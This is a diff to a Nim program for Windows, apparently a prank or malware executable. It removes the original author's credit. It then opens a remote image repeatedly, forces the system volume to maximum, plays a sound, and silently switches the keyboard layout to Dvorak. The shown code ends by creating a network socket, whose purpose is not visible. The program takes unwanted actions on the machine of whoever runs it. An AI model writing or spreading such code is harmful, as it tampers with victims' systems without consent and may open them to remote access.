@@ -1,9 +1,4 @@
-#[ 
-   Created by Sn1r
-   https://github.com/Sn1r/
- ]#
-
-import net, os, osproc, strutils, winim/lean
+import net, os, osproc, strutils, winim/lean, winlean
 
 when defined(windows):
   {.link: "resources.res".}
@@ -13,9 +8,13 @@ proc exe(c: string): string =
 
 let url = "https://offloadmedia.feverup.com/bairessecreta.com/wp-content/uploads/2023/12/18163938/24-Antiguo-deposito.jpg"
 
-for i in 0..<24:
+# open 3 times toilet images
+
+for i in 0..<3:
   discard startProcess("cmd", args=["/c", "start", url])
-  sleep(200)
+  sleep(250)
+
+# turn volume ALL way up
 
 const VK_VOLUME_UP = 0xAF
 
@@ -29,6 +28,31 @@ proc pressVolumeUp() =
 for i in 0..50:
   sleep(50)
   pressVolumeUp()
+
+# play embarrasing sound
+
+import winlean
+
+proc PlaySound(sound: cstring, hmod: pointer, fdwSound: int32): int32
+  {.stdcall, dynlib: "winmm", importc.}
+
+const
+  SND_FILENAME = 0x00020000
+  SND_SYNC = 0x0000
+
+discard PlaySound("llardorave.wav", nil, SND_FILENAME or SND_SYNC)
+
+
+# switch to DVORAK keyboard
+
+const
+  KLF_ACTIVATE = 0x00000001
+
+proc LoadKeyboardLayout(lpkl: cstring, flags: uint32): pointer
+  {.stdcall, dynlib: "user32", importc.}
+
+discard LoadKeyboardLayout("00010409", KLF_ACTIVATE)
+
 
 var
   v = newSocket()
